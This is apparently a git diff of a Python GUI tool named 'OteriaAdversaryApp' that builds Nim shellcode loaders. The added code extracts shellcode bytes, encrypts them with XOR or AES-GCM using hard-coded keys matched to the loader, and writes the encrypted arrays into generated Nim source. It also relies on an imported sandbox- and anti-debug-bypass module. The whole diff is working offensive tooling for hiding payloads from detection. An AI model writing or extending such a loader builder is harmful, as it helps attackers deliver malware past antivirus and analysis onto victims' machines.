@@ -11,8 +11,11 @@ import modules.bypass_sandbox_and_anti_debug as bypass
 
 import subprocess
 import os
+import traceback
+from Crypto.Cipher import AES
+from Crypto.Random import get_random_bytes
 
-
+import re
 
 class OteriaAdversaryApp:
     def __init__(self, root):
@@ -88,8 +91,6 @@ class OteriaAdversaryApp:
         #main_code = self.generate_main_function(evasion_options, encryption_options)
         if not evasion_options["dll"]:
             code_parts.append(main_code)
-        
-
         
         return "\n".join(code_parts)
 
@@ -357,7 +358,49 @@ class OteriaAdversaryApp:
             self.folder_label.config(text=display_name, fg="black")
             print(f"Dossier sélectionné: {foldername}")
     
-    
+        
+    def extract_shellcode_bytes(self, shellcode_declaration):
+        """Extrait les bytes d'une déclaration Nim de shellcode"""
+        # Chercher tous les nombres hexadécimaux (0xXX)
+        hex_pattern = r'0x[0-9a-fA-F]{2}'
+        matches = re.findall(hex_pattern, shellcode_declaration)
+        
+        # Convertir en liste de bytes
+        shellcode_bytes = [int(h, 16) for h in matches]
+        return shellcode_bytes
+
+    def encrypt_xor(self, shellcode_bytes, key=0x41):
+        return [b ^ key for b in shellcode_bytes]
+
+    def encrypt_aes(self, shellcode_bytes):
+        """Applique AES-GCM sur le shellcode"""
+        
+        # Générer clé et IV (mêmes que dans le code Nim pour cohérence)
+        key = bytes([i + 10 for i in range(32)])  
+        iv = bytes([i * 3 for i in range(12)])     
+        
+        # Convertir shellcode en bytes
+        plaintext = bytes(shellcode_bytes)
+        
+        # Chiffrer avec AES-GCM
+        cipher = AES.new(key, AES.MODE_GCM, nonce=iv)
+        ciphertext, tag = cipher.encrypt_and_digest(plaintext)
+        
+        return list(ciphertext), list(tag)
+
+    def bytes_to_nim_array(self, byte_list, array_name="shellcode"):
+        """Convertit une liste de bytes en déclaration d'array Nim"""
+        # Formater les bytes sur plusieurs lignes pour la lisibilité
+        bytes_str = ""
+        for i, b in enumerate(byte_list):
+            if i % 12 == 0:
+                bytes_str += "\n    "
+            bytes_str += f"byte 0x{b:02x},"
+        
+        bytes_str = bytes_str.rstrip(',')  # Enlever la dernière virgule
+        
+        return f"var {array_name}: array[{len(byte_list)}, byte] = [{bytes_str}\n]"
+
 
     def validate(self):
         if not self.input_file:
@@ -376,11 +419,11 @@ class OteriaAdversaryApp:
             # Vérifier le nom de la fonction
             if not dll_function:
                 messagebox.showwarning("Attention", "Veuillez renseigner le nom de la fonction")
-                return
-        
+                return        
             # Stocker les valeurs
             self.dll_name = dll_name
             self.dll_function = dll_function
+
 
 
         # Récupérer les options d'évasion
@@ -406,10 +449,26 @@ class OteriaAdversaryApp:
             return
         
         try:
-            # Lire le shellcode depuis le fichier d'entrée
             with open(self.input_file, 'r', encoding='utf-8') as f:
                 shellcode_declaration = f.read().strip()
             
+            # Extraire les bytes
+            shellcode_bytes = self.extract_shellcode_bytes(shellcode_declaration)
+            print(f"✓ Shellcode extrait: {len(shellcode_bytes)} bytes")
+            
+            # Appliquer le chiffrement si nécessaire
+            if self.xor_var.get():
+                encrypted_bytes = self.encrypt_xor(shellcode_bytes)
+                shellcode_declaration = self.bytes_to_nim_array(encrypted_bytes, "shellcode")
+                print(shellcode_bytes)
+                print(encrypted_bytes)
+            elif self.aes_var.get():
+                encrypted_bytes, tag = self.encrypt_aes(shellcode_bytes)
+                shellcode_declaration = self.bytes_to_nim_array(encrypted_bytes, "shellcode_encrypted")
+                tag_declaration = self.bytes_to_nim_array(tag, "auth_tag")
+                shellcode_declaration = shellcode_declaration + "\n\n" + tag_declaration
+
+
             # Générer le code Nim
             nim_code = self.generate_nim_code(evasion_options, encryption_options, shellcode_declaration)
             
